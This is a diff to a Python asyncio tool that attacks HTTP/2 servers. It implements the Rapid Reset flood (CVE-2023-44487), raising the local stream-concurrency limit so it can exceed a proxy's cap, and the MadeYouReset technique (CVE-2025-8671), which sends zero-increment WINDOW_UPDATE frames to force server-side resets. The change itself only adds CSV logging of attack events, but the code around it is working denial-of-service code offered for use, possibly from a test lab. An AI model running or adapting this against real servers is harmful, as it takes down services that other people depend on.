@@ -1,6 +1,7 @@
 #!/usr/bin/env python3
 import argparse
 import asyncio
+import csv
 import ssl
 import struct
 import time
@@ -9,6 +10,9 @@ import h2.connection
 import h2.errors
 import h2.settings
 
+
+def now_ms():
+    return int(time.time() * 1000)
 
 def build_zero_window_update(stream_id):
     # [RFC 9113 Sec 6.9 / CVE-2025-8671] 9-byte frame header (Length=4, Type=0x08 WINDOW_UPDATE, Flags=0)
@@ -39,13 +43,12 @@ async def open_h2_socket(host, port):
         writer.write(conn.data_to_send())
         await writer.drain()
 
-    # [CVE-2023-44487] Override local view of peer MAX_CONCURRENT_STREAMS in `h2` so over-concurrency
-    # mode can transmit HEADERS past the proxy's advertised limit of 100 without client-side errors.
+    # [CVE-2023-44487] Override local peer MAX_CONCURRENT_STREAMS in `h2` so over-concurrency can exceed 100
     conn.remote_settings[h2.settings.SettingCodes.MAX_CONCURRENT_STREAMS] = 1000000
     return reader, writer, conn
 
 
-async def attack_worker(worker_id, args, stats, stop_event):
+async def attack_worker(worker_id, args, stats, stop_event, csv_writer):
     req_headers = [
         (":method", "GET"),
         (":path", args.path),
@@ -62,6 +65,7 @@ async def attack_worker(worker_id, args, stats, stop_event):
         try:
             reader, writer, conn = await open_h2_socket(args.host, args.port)
             stats["reconnects"] += 1
+            csv_writer.writerow([now_ms(), worker_id, "CONNECT", stats["sent"], stats["reconnects"]])
 
             while not stop_event.is_set():
                 if args.streams > 0 and stats["sent"] >= args.streams:
@@ -76,8 +80,7 @@ async def attack_worker(worker_id, args, stats, stop_event):
                     writer.write(conn.data_to_send())
                     await writer.drain()
                 elif args.mode == "madeyoureset":
-                    # [CVE-2025-8671] Flush HEADERS first so proxy dispatches to backend (Phantom Stream),
-                    # then send 0-increment WINDOW_UPDATE to force a server-side reset (SERVER_RST).
+                    # [CVE-2025-8671] Flush HEADERS first (for Phantom Streams), then 0-increment WINDOW_UPDATE (for SERVER_RST)
                     writer.write(conn.data_to_send())
                     await writer.drain()
                     await asyncio.sleep(0.001)  # [RANDOM] 1ms gap so proxy processes HEADERS before WINDOW_UPDATE(0)
@@ -119,8 +122,13 @@ async def run_attack(args):
     stop_event = asyncio.Event()
     start = time.perf_counter()
 
+    csv_file = open("/home/ubuntu/attack_events.csv", "w", newline="")
+    csv_writer = csv.writer(csv_file)
+    csv_writer.writerow(["timestamp_ms", "worker_id", "event", "sent_total", "reconnects"])
+    csv_writer.writerow([now_ms(), -1, "ATTACK_START", 0, 0])
+
     workers = [
-        asyncio.create_task(attack_worker(i, args, stats, stop_event))
+        asyncio.create_task(attack_worker(i, args, stats, stop_event, csv_writer))
         for i in range(args.connections)
     ]
 
@@ -131,6 +139,10 @@ async def run_attack(args):
     await asyncio.gather(*workers, return_exceptions=True)
     elapsed = max(time.perf_counter() - start, 1e-6)
     rps = stats["sent"] / elapsed
+
+    csv_writer.writerow([now_ms(), -1, "ATTACK_END", stats["sent"], stats["reconnects"]])
+    csv_file.flush()
+    csv_file.close()
 
     summary = (
         f"MODE={args.mode} "
